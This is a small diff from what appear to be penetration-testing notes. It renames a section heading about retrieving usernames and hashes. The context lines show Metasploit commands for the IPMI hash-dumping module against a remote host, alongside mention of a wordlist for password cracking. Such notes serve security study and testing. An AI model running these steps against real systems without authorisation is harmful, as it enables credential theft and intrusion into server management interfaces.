@@ -119,7 +119,7 @@ for an eight-character password
 
 NOTE: try changing the wordlist text file parameter 
 
-===RETRIEVING HASHES===
+===RETRIEVING USERNAMES+HASHES===
 msf6 > use auxiliary/scanner/ipmi/ipmi_dumphashes 
 msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) > set rhosts <host>
 msf6 auxiliary(scanner/ipmi/ipmi_dumphashes) > show options 
